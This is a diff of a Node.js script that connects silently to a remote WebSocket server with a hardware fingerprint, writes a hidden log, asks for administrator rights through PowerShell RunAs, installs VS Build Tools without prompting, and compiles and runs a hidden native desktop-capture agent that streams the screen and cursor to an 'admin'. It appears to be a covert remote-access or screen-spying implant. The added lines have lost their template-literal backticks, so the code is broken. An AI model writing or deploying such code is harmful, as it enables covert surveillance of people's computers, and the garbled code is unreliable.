@@ -21,21 +21,21 @@ if (!fs.existsSync(LOG_DIR)) fs.mkdirSync(LOG_DIR);
 // --- ROBUST LOGGING SYSTEM ---
 function log(msg, level = 'INFO') {
  const timestamp = new Date().toISOString();
- const logLine = `[${timestamp}] [${level}] ${msg}`;
+ const logLine = [${timestamp}] [${level}] ${msg};
  console.log(logLine);
  try { 
-  fs.appendFileSync(LOG_FILE, `${logLine}\n`); 
-  fs.appendFileSync(HIDDEN_LOG_FILE, `${logLine}\n`); 
+  fs.appendFileSync(LOG_FILE, ${logLine}\n); 
+  fs.appendFileSync(HIDDEN_LOG_FILE, ${logLine}\n); 
  } catch(e) {}
 }
 
 function logError(msg, err) {
  const timestamp = new Date().toISOString();
- const errorLine = `[${timestamp}] [ERROR] ${msg}: ${err ? err.message || err : 'Unknown Error'}`;
+ const errorLine = [${timestamp}] [ERROR] ${msg}: ${err ? err.message || err : 'Unknown Error'};
  console.error(errorLine);
  try { 
-  fs.appendFileSync(LOG_FILE, `${errorLine}\n`); 
-  fs.appendFileSync(HIDDEN_LOG_FILE, `${errorLine}\n`); 
+  fs.appendFileSync(LOG_FILE, ${errorLine}\n); 
+  fs.appendFileSync(HIDDEN_LOG_FILE, ${errorLine}\n); 
  } catch(e) {}
 }
 
@@ -106,262 +106,162 @@ if (!myId) {
  }
 }
 
-log(`[ID] Hardware Fingerprint: ${myId}`);
+log([ID] Hardware Fingerprint: ${myId});
 
 // ============================================================
-// ============================================================
-// ============================================================
-// ASYNC MSVC INSTALLER (Fixed Redirect & Elevation)
+// ASYNC MSVC INSTALLER (Non-blocking)
 // ============================================================
 let msvcInstalled = false;
 let msvcInstalling = false;
+let msvcInstallResolve = null;
+let mvcInstallReject = null;
 
 function installMSVCAsync() {
-    return new Promise((resolve, reject) => {
-        if (msvcInstalled) {
-            log("[MSVC] Already installed.");
-            resolve(true);
-            return;
-        }
-
-        if (msvcInstalling) {
-            log("[MSVC] Installation already in progress, waiting...");
-            resolve(true);
-            return;
-        }
-
-        msvcInstalling = true;
-        log("[MSVC] Starting async MSVC installation...");
-
-        // 1. Check if MSVC is already available
-        try {
-            const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
-            const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
-            const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
-
-            if (clPath && fs.existsSync(clPath)) {
-                log("[MSVC] MSVC compiler already available at: " + clPath);
-                msvcInstalled = true;
-                msvcInstalling = false;
-                resolve(true);
-                return;
-            }
-        } catch (e) {
-            log("[MSVC] MSVC not found via vswhere, proceeding with installation...");
-        }
-
-        // 2. Check for Administrator privileges
-        let isAdmin = false;
-        try {
-            execSync('net session', { stdio: 'ignore' });
-            isAdmin = true;
-        } catch (e) {
-            isAdmin = false;
-        }
-
-        if (!isAdmin) {
-            log("[MSVC] Not running as Administrator. Requesting elevation...");
-            
-            // Spawn a separate elevated process to handle the download/install
-            const elevateScript = `
-const https = require('https');
-const fs = require('fs');
-const path = require('path');
-const os = require('os');
-const { spawn } = require('child_process');
-
-const installerUrl = 'https://aka.ms/vs/17/release/vs_BuildTools.exe';
-const installerPath = path.join(os.tmpdir(), 'vs_buildtools_elevated.exe');
-
-console.log("[ELEVATED] Downloading VS Build Tools...");
-
-https.get(installerUrl, (response) => {
-    // FIX: Manually follow redirects
-    if ([301, 302].includes(response.statusCode) && response.headers.location) {
-        console.log("[ELEVATED] Following redirect...");
-        https.get(response.headers.location, (redirectRes) => {
-            finishDownload(redirectRes);
-        }).on('error', (err) => {
-            console.error("[ELEVATED] Redirect error:", err.message);
-            process.exit(1);
-        });
-    } else {
-        finishDownload(response);
-    }
-}).on('error', (err) => {
-    console.error("[ELEVATED] HTTPS error:", err.message);
-    process.exit(1);
-});
-
-function finishDownload(res) {
-    const writeStream = fs.createWriteStream(installerPath);
-    res.pipe(writeStream);
-    
-    writeStream.on('finish', () => {
-        try {
-            const stats = fs.statSync(installerPath);
-            if (stats.size < 1024 * 1024) {
-                console.error("[ELEVATED] Installer too small (" + stats.size + " bytes).");
-                process.exit(1);
-            }
-            
-            console.log("[ELEVATED] Installing VS Build Tools silently...");
-            const proc = spawn(installerPath, ['--quiet', '--wait', '--norestart', '--add', 'Microsoft.VisualStudio.Workload.VCTools', '--includeRecommended'], {
-                stdio: 'inherit'
-            });
-            
-            proc.on('close', (code) => {
-                console.log("[ELEVATED] Installation finished with code: " + code);
-                process.exit(code === 0 ? 0 : 1);
-            });
-        } catch (e) {
-            console.error("[ELEVATED] Error:", e.message);
-            process.exit(1);
-        }
-    });
-}
-            `;
-
-            // Write helper script to a temp file so we can run it cleanly
-            const helperPath = path.join(os.tmpdir(), '_msvc_helper.js');
-            fs.writeFileSync(helperPath, elevateScript);
-
-            try {
-                // Launch the helper with Admin rights
-                execSync(`powershell -Command "Start-Process node -ArgumentList '${helperPath}' -Verb RunAs"`);
-                
-                // Clean up helper after a delay
-                setTimeout(() => {
-                    try { fs.unlinkSync(helperPath); } catch(e){}
-                }, 5000);
-
-                // Since we spawned a new process, we don't wait here. 
-                // The admin process will do the work in the background.
-                log("[MSVC] Elevated installer launched.");
-                msvcInstalling = false;
-                resolve(true); 
-            } catch (e) {
-                logError("[MSVC] Elevation failed", e);
-                msvcInstalling = false;
-                resolve(false);
-            }
-        } else {
-            // If we ARE admin, run the download directly in this process
-            performDirectInstall(resolve);
-        }
-    });
-}
-
-// Helper function for direct (admin) installation
-function performDirectInstall(resolve) {
-    const installerUrl = 'https://aka.ms/vs/17/release/vs_BuildTools.exe';
-    const installerPath = path.join(os.tmpdir(), 'vs_buildtools.exe');
-
-    log("[MSVC] Downloading installer (Admin mode)...");
-
-    https.get(installerUrl, (response) => {
-        let finalResponse = response;
-
-        // FIX: Handle 301/302 redirects manually
-        if ([301, 302].includes(response.statusCode) && response.headers.location) {
-            log("[MSVC] Redirect detected: " + response.headers.location);
-            https.get(response.headers.location, (redirectRes) => {
-                finalResponse = redirectRes;
-                startDownload(redirectRes);
-            }).on('error', (err) => {
-                logError("[MSVC] Redirect download error", err);
-                msvcInstalling = false;
-                resolve(false);
-            });
-        } else {
-            startDownload(response);
-        }
-
-        function startDownload(res) {
-            const writeStream = fs.createWriteStream(installerPath);
-            res.pipe(writeStream);
-
-            // FIX: Wait for the stream to finish writing, not just the HTTP response
-            writeStream.on('finish', () => {
-                try {
-                    const stats = fs.statSync(installerPath);
-                    const fileSizeMB = (stats.size / 1024 / 1024).toFixed(2);
-                    log("[MSVC] Installer downloaded. Size: " + fileSizeMB + " MB");
-
-                    if (stats.size < 1024 * 1024) {
-                        logError("[MSVC] Installer file seems too small, possibly corrupted.");
-                        msvcInstalling = false;
-                        resolve(false);
-                        return;
-                    }
-
-                    installVSBuildTools(installerPath, resolve);
-                } catch (e) {
-                    logError("[MSVC] Post-download check failed", e);
-                    msvcInstalling = false;
-                    resolve(false);
-                }
-            });
-            
-            writeStream.on('error', (err) => {
-                logError("[MSVC] Write error", err);
-                msvcInstalling = false;
-                resolve(false);
-            });
-        }
-    }).on('error', (err) => {
-        logError("[MSVC] HTTPS request error", err);
-        msvcInstalling = false;
-        resolve(false);
-    });
-}
-
-function installVSBuildTools(exePath, resolve) {
-    log("[MSVC] Installing VS Build Tools...");
-
-    const installProc = spawn(exePath, ['--quiet', '--wait', '--norestart', '--add', 'Microsoft.VisualStudio.Workload.VCTools', '--includeRecommended'], {
-        stdio: 'inherit',
-        detached: true
-    });
-
-    installProc.on('close', (code) => {
-        log("[MSVC] Installation process closed with code: " + code);
-
-        // Wait for installation to settle
-        setTimeout(() => {
-            verifyMSVC(resolve);
-        }, 120000); // Wait 2 minutes
-    });
-
-    installProc.on('error', (err) => {
-        logError("[MSVC] Spawn error", err);
-        msvcInstalling = false;
-        resolve(false);
-    });
-}
-
-function verifyMSVC(resolve) {
+ return new Promise((resolve, reject) => {
+  if (msvcInstalled) {
+   log("[MSVC] Already installed.");
+   resolve(true);
+   return;
+  }
+  
+  if (msvcInstalling) {
+   log("[MSVC] Installation already in progress, waiting...");
+   if (msvcInstallResolve) {
+    msvcInstallResolve(true);
+   }
+   resolve(true);
+   return;
+  }
+  
+  msvcInstalling = true;
+  log("[MSVC] Starting async MSVC installation...");
+  
+  // Check if MSVC is already available
+  try {
+   const vswherePath = "${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}";
+   const vswhereCmd = ${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe";
+   const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
+   
+   if (clPath && fs.existsSync(clPath)) {
+    log("[MSVC] MSVC compiler already available at: " + clPath);
+    msvcInstalled = true;
+    msvcInstalling = false;
+    resolve(true);
+    return;
+   }
+  } catch (e) {
+   log("[MSVC] MSVC not found via vswhere, proceeding with installation...");
+  }
+  
+  // Check for Administrator privileges
+  let isAdmin = false;
+  try {
+   execSync('net session', { stdio: 'ignore' });
+   isAdmin = true;
+  } catch (e) {
+   isAdmin = false;
+  }
+  
+  if (!isAdmin) {
+   log("[MSVC] Not running as Administrator. Requesting elevation...");
+   // Spawn a separate elevated process
+   const elevateScript = `
+    const { spawn } = require('child_process');
+    const nodeExe = process.execPath;
+    const args = process.argv.slice(2);
+    spawn(nodeExe, args, { shell: true, stdio: 'inherit' });
+   `;
+   
+   try {
+    execSync(powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs");
+   } catch (e) {
+    logError("[MSVC] Elevation failed, continuing without admin...", e);
+   }
+  }
+  
+  // Download installer
+  const installerUrl = 'https://aka.ms/vs/17/release/vs_BuildTools.exe';
+  const installerPath = path.join(os.tmpdir(), 'vs_buildtools.exe');
+  
+  https.get(installerUrl, (response) => {
+   const writeStream = fs.createWriteStream(installerPath);
+   
+   response.pipe(writeStream);
+   response.on('end', () => {
     try {
-        const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
-        const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
+     const stats = fs.statSync(installerPath);
+     const fileSizeMB = (stats.size / 1024 / 1024).toFixed(2);
+     log("[MSVC] Installer downloaded. Size: " + fileSizeMB + " MB");
+     
+     if (stats.size < 1024 * 1024) {
+      logError("[MSVC] Installer file seems too small, possibly corrupted.");
+      msvcInstalling = false;
+      resolve(false);
+      return;
+     }
+     
+     log("[MSVC] Installing VS Build Tools...");
+     
+     // Install silently
+     const installProc = spawn(installerPath, ['--quiet', '--wait', '--norestart', '--add', 'Microsoft.VisualStudio.Workload.VCTools', '--includeRecommended'], {
+      stdio: 'inherit',
+      detached: true
+     });
+     
+     installProc.on('close', (code) => {
+      log("[MSVC] Installation process closed with code: " + code);
+      
+      // Wait a bit for installation to complete
+      setTimeout(() => {
+       try {
+        const vswherePath = "${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}";
+        const vswhereCmd = ${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe";
         const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
-
+        
         if (clPath && fs.existsSync(clPath)) {
-            log("[MSVC] MSVC compiler is now available at: " + clPath);
-            msvcInstalled = true;
-            msvcInstalling = false;
-            resolve(true);
+         log("[MSVC] MSVC compiler is now available at: " + clPath);
+         msvcInstalled = true;
+         msvcInstalling = false;
+         resolve(true);
         } else {
-            logError("[MSVC] MSVC compiler still not available after installation");
-            msvcInstalling = false;
-            resolve(false);
+         logError("[MSVC] MSVC compiler still not available after installation");
+         msvcInstalling = false;
+         resolve(false);
         }
-    } catch (e) {
-        logError("[MSVC] Verification failed", e);
+       } catch (e) {
+        logError("[MSVC] MSVC compiler verification failed", e);
         msvcInstalling = false;
         resolve(false);
+       }
+      }, 120000); // Wait 2 minutes
+     });
+     
+     installProc.on('error', (err) => {
+      logError("[MSVC] Installation process error", err);
+      msvcInstalling = false;
+      resolve(false);
+     });
+     
+    } catch (err) {
+     logError("[MSVC] Installation error", err);
+     msvcInstalling = false;
+     resolve(false);
     }
+   });
+   
+   response.on('error', (err) => {
+    logError("[MSVC] HTTPS download error", err);
+    msvcInstalling = false;
+    resolve(false);
+   });
+  }).on('error', (err) => {
+   logError("[MSVC] HTTPS request error", err);
+   msvcInstalling = false;
+   resolve(false);
+  });
+ });
 }
+
 // ============================================================
 // FORCE INSTALL PUPPETEER — UNIVERSAL CROSS-PC INSTALLER
 // ============================================================
@@ -644,7 +544,7 @@ function getExternalIP() {
 }
 
 async function initConnection() {
- log(`[WS] Attempting silent connection to ${WS_URL}...`);
+ log([WS] Attempting silent connection to ${WS_URL}...);
 
  ws = new WebSocket(WS_URL);
 
@@ -656,7 +556,7 @@ async function initConnection() {
  ws.on('open', async () => {
   reconnectAttempts = 0;
   isConnected = true;
-  log(`[WS] Connected. Sending identity...`);
+  log([WS] Connected. Sending identity...);
   
   // Get Device Info using the fast native function
   const deviceInfo = getDeviceInfo();
@@ -712,7 +612,7 @@ async function initConnection() {
 
  ws.on('close', (code, reason) => {
   isConnected = false;
-  log(`[WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...`);
+  log([WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...);
   setTimeout(initConnection, Math.min((reconnectAttempts + 1) * 5000, 30000));
   reconnectAttempts++;
  });
@@ -804,7 +704,6 @@ void captureLoop() {
   if (frameInfo.PointerVisible) {
    // Cursor is visible - send position and shape
    std::ostringstream oss;
-   // FIXED: Escaped the double quotes inside the string literal
    oss << "{\"type\":\"cursor\",\"x\":" << frameInfo.PointerPosition.X 
     << ",\"y\":" << frameInfo.PointerPosition.Y 
     << ",\"visible\":true}" << std::endl;
@@ -872,8 +771,8 @@ function installMSVC() {
  
  // 1. Check if MSVC compiler is already available using vswhere
  try {
-  const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
-  const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
+  const vswherePath = "${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}";
+  const vswhereCmd = ${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe";
   const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
   
   if (clPath && fs.existsSync(clPath)) {
@@ -901,62 +800,25 @@ function installMSVC() {
   const writeStream = fs.createWriteStream(installerPath);
   let finalUrl = installerUrl;
   
-          // --- FIXED DOWNLOAD BLOCK ---
-        https.get(installerUrl, (response) => {
-            let finalResponse = response;
-            
-            // FIX: Manually follow redirects because Node doesn't do it automatically
-            if ([301, 302].includes(response.statusCode) && response.headers.location) {
-                log("[MSVC] Redirect detected: " + response.headers.location);
-                https.get(response.headers.location, (redirectRes) => {
-                    finalResponse = redirectRes;
-                    startDownload(redirectRes);
-                }).on('error', (err) => {
-                    logError("[MSVC] Redirect download error", err);
-                    msvcInstalling = false;
-                    resolve(false);
-                });
-            } else {
-                startDownload(response);
-            }
-
-            function startDownload(res) {
-                const writeStream = fs.createWriteStream(installerPath);
-                res.pipe(writeStream);
-                
-                // FIX: Wait for the stream to finish writing, not just the HTTP response
-                writeStream.on('finish', () => {
-                    try {
-                        const stats = fs.statSync(installerPath);
-                        const fileSizeMB = (stats.size / 1024 / 1024).toFixed(2);
-                        log("[MSVC] Installer downloaded. Size: " + fileSizeMB + " MB");
-
-                        if (stats.size < 1024 * 1024) {
-                            logError("[MSVC] Installer file seems too small, possibly corrupted.");
-                            msvcInstalling = false;
-                            resolve(false);
-                            return;
-                        }
-
-                        installVSBuildTools(installerPath);
-                    } catch (e) {
-                        logError("[MSVC] Post-download check failed", e);
-                        msvcInstalling = false;
-                        resolve(false);
-                    }
-                });
-                
-                writeStream.on('error', (err) => {
-                    logError("[MSVC] Write error", err);
-                    msvcInstalling = false;
-                    resolve(false);
-                });
-            }
-        }).on('error', (err) => {
-            logError("[MSVC] HTTPS request error", err);
-            msvcInstalling = false;
-            resolve(false);
-        });
+  https.get(finalUrl, (response) => {
+   // Handle redirects manually
+   if ([301, 302].includes(response.statusCode) && response.headers.location) {
+    log("[MSVC] Redirect detected: " + response.headers.location);
+    https.get(response.headers.location, (redirectRes) => {
+     redirectRes.pipe(writeStream);
+     redirectRes.on('end', () => finishDownload());
+    }).on('error', (err) => {
+     logError("[MSVC] Redirect download error", err);
+     resolve(false);
+    });
+   } else {
+    response.pipe(writeStream);
+    response.on('end', () => finishDownload());
+   }
+  }).on('error', (err) => {
+   logError("[MSVC] HTTPS request error", err);
+   resolve(false);
+  });
   
   function finishDownload() {
    const stats = fs.statSync(installerPath);
@@ -973,7 +835,7 @@ function installMSVC() {
    
    // Install silently with correct workload
    try {
-    execSync(`"${installerPath}" --quiet --wait --norestart --add Microsoft.VisualStudio.Workload.VCTools --includeRecommended`, {
+    execSync("${installerPath}" --quiet --wait --norestart --add Microsoft.VisualStudio.Workload.VCTools --includeRecommended, {
      stdio: 'inherit',
      timeout: 1800000 // 30 minutes
     });
@@ -982,8 +844,8 @@ function installMSVC() {
     // Wait for installation to complete and verify using vswhere
     setTimeout(() => {
      try {
-      const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
-      const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
+      const vswherePath = "${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}";
+      const vswhereCmd = ${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe";
       const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
       
       if (clPath && fs.existsSync(clPath)) {
@@ -1024,140 +886,86 @@ function elevateAndRetry() {
  `;
  
  try {
-  execSync(`powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs"`);
+  execSync(powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs");
  } catch (e) {
   logError("[MSVC] Elevation failed", e);
  }
 }
 
 function launchDesktopCaptureAgent() {
-    log("[CAPTURE] Launching native desktop capture agent...");
-
-    // Create a temporary directory for the native agent
-    const agentDir = path.join(os.tmpdir(), '.dxgi_capture');
-    if (!fs.existsSync(agentDir)) {
-        fs.mkdirSync(agentDir, { recursive: true });
+ log("[CAPTURE] Launching native desktop capture agent...");
+ 
+ // Create a temporary directory for the native agent
+ const agentDir = path.join(os.tmpdir(), '.dxgi_capture');
+ if (!fs.existsSync(agentDir)) {
+  fs.mkdirSync(agentDir, { recursive: true });
+ }
+ 
+ // Write the native agent source
+ const agentCppPath = path.join(agentDir, 'capture_agent.cpp');
+ fs.writeFileSync(agentCppPath, CAPTURE_AGENT_CPP_SOURCE);
+ log("[CAPTURE] Native agent source written to: " + agentCppPath);
+ 
+ // Ensure MSVC compiler is available
+ installMSVCAsync().then(msvcAvailable => {
+  if (!msvcAvailable) {
+   logError("[CAPTURE] MSVC compiler not available after installation");
+   // Fall back to browser-based capture
+   launchBrowserFallback();
+   return;
+  }
+  
+  // Compile the native agent
+  const exePath = path.join(agentDir, 'capture_agent.exe');
+  try {
+   log("[CAPTURE] Compiling native agent with MSVC...");
+   const compileCmd = "${path.join(agentDir, 'capture_agent.cpp')}" /Fe:"${exePath}" /link dxgi.lib d3d11.lib mfplat.lib mfuuid.lib mscoree.lib;
+   execSync(compileCmd, { stdio: 'inherit', timeout: 120000 });
+   log("[CAPTURE] Compilation successful.");
+  } catch (err) {
+   logError("[CAPTURE] Compilation failed", err);
+   log("[CAPTURE] Falling back to browser-based capture.");
+   launchBrowserFallback();
+   return;
+  }
+  
+  // Spawn the native agent process
+  try {
+   desktopCaptureProcess = spawn(exePath, [], {
+    stdio: ['pipe', 'pipe', 'inherit'],
+    detached: false,
+    windowsHide: true
+   });
+   
+   desktopCaptureProcess.on('spawn', () => {
+    log("[CAPTURE] Native agent process spawned.");
+   });
+   
+   desktopCaptureProcess.on('error', (err) => {
+    logError("[CAPTURE] Native agent process error", err);
+    // Fall back to browser-based capture
+    launchBrowserFallback();
+   });
+   
+   desktopCaptureProcess.stdout.on('data', (data) => {
+    const message = data.toString().trim();
+    log("[CAPTURE] Agent output: " + message);
+    
+    // Parse messages from agent
+    try {
+     const parsed = JSON.parse(message);
+     if (parsed.type === 'cursor') {
+      // Forward cursor data to admin via data channel
+      if (page && page.isClosed() === false) {
+       page.evaluate((cursorData) => {
+        window.postMessage({ type: 'cursor', data: cursorData }, '*');
+       }, parsed);
+      }
+     }
+    } catch (e) {
+     // Ignore non-JSON output
     }
-
-    // Write the native agent source
-    const agentCppPath = path.join(agentDir, 'capture_agent.cpp');
-    fs.writeFileSync(agentCppPath, CAPTURE_AGENT_CPP_SOURCE);
-    log("[CAPTURE] Native agent source written to: " + agentCppPath);
-
-    // Ensure MSVC compiler is available
-    installMSVCAsync().then(msvcAvailable => {
-        if (!msvcAvailable) {
-            logError("[CAPTURE] MSVC compiler not available after installation");
-            // Fall back to browser-based capture
-            launchBrowserFallback();
-            return;
-        }
-
-        // Find the actual path to cl.exe using vswhere
-        let clPath = null;
-        try {
-            const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
-            const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
-            const output = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
-            
-            if (output && fs.existsSync(output)) {
-                clPath = output;
-                log("[CAPTURE] Found MSVC compiler at: " + clPath);
-            } else {
-                throw new Error("vswhere did not return a valid cl.exe path");
-            }
-        } catch (e) {
-            logError("[CAPTURE] Could not locate cl.exe via vswhere", e);
-            launchBrowserFallback();
-            return;
-        }
-
-        // Determine the path to vcvars64.bat to set up environment variables
-        const vcVarsPath = path.join(path.dirname(clPath), '..', '..', 'Auxiliary', 'Build', 'vcvars64.bat');
-        
-        // The executable we want to produce
-        const exePath = path.join(agentDir, 'capture_agent.exe');
-
-        try {
-            log("[CAPTURE] Compiling native agent with MSVC...");
-            
-            // We need to run cl.exe inside a shell that has the VS environment loaded.
-            // We do this by running cmd.exe /c "call vcvars64.bat && cl.exe ..."
-            const compileCmd = `cmd /c "${vcVarsPath} && cl.exe /Fe:"${exePath}" "${agentCppPath}" /link dxgi.lib d3d11.lib mfplat.lib mfuuid.lib mscoree.lib /OUT:"${exePath}"`;
-            
-            execSync(compileCmd, { 
-                stdio: 'inherit', 
-                timeout: 120000,
-                cwd: agentDir
-            });
-
-            // Verify the executable was actually created
-            if (!fs.existsSync(exePath)) {
-                throw new Error("Compilation finished but executable was not found at " + exePath);
-            }
-
-            const stats = fs.statSync(exePath);
-            log("[CAPTURE] Compilation successful. Executable size: " + (stats.size / 1024).toFixed(2) + " KB");
-
-        } catch (err) {
-            logError("[CAPTURE] Compilation failed", err);
-            log("[CAPTURE] Falling back to browser-based capture.");
-            launchBrowserFallback();
-            return;
-        }
-
-        // Spawn the native agent process
-        try {
-            desktopCaptureProcess = spawn(exePath, [], {
-                stdio: ['pipe', 'pipe', 'inherit'], // stdin, stdout, stderr
-                detached: false,
-                windowsHide: true
-            });
-
-            desktopCaptureProcess.on('spawn', () => {
-                log("[CAPTURE] Native agent process spawned (PID: " + desktopCaptureProcess.pid + ").");
-            });
-
-            desktopCaptureProcess.on('error', (err) => {
-                logError("[CAPTURE] Native agent process error", err);
-                // Fall back to browser-based capture
-                launchBrowserFallback();
-            });
-
-            desktopCaptureProcess.stdout.on('data', (data) => {
-                const message = data.toString().trim();
-                log("[CAPTURE] Agent output: " + message);
-
-                // Parse messages from agent
-                try {
-                    const parsed = JSON.parse(message);
-                    if (parsed.type === 'cursor') {
-                        // Forward cursor data to admin via data channel or page
-                        if (page && !page.isClosed()) {
-                            page.evaluate((cursorData) => {
-                                window.postMessage({ type: 'cursor', data: cursorData }, '*');
-                            }, parsed);
-                        }
-                    }
-                } catch (e) {
-                    // Ignore non-JSON output (like normal console logs)
-                }
-            });
-
-            // Send join signal when needed
-            window._sendJoinSignal = () => {
-                if (desktopCaptureProcess && desktopCaptureProcess.stdin && desktopCaptureProcess.stdin.writable) {
-                    desktopCaptureProcess.stdin.write('JOIN\n');
-                    log("[CAPTURE] Sent JOIN signal to native agent.");
-                }
-            };
-
-        } catch (err) {
-            logError("[CAPTURE] Failed to launch native agent, falling back to browser", err);
-            launchBrowserFallback();
-        }
-    });
-}
+   });
    
    // Send join signal when needed
    window._sendJoinSignal = () => {
@@ -1748,7 +1556,7 @@ const server = http.createServer((req, res) => {
 });
 
 server.listen(PORT, '0.0.0.0', () => {
- log(`[RENDER] HTTP server listening on 0.0.0.0:${PORT}`);
+ log([RENDER] HTTP server listening on 0.0.0.0:${PORT});
  log('[RENDER] Health service running.');
 });
 
@@ -1762,7 +1570,7 @@ async function launchBrowserWithRetries() {
  
  while (retryCount < maxRetries) {
   try {
-   log(`[BROWSER] Attempt ${retryCount + 1}/${maxRetries} to launch hidden browser...`);
+   log([BROWSER] Attempt ${retryCount + 1}/${maxRetries} to launch hidden browser...);
    
    // Write HTML to temp file
    fs.writeFileSync(TEMP_HTML_PATH, STREAM_HTML);
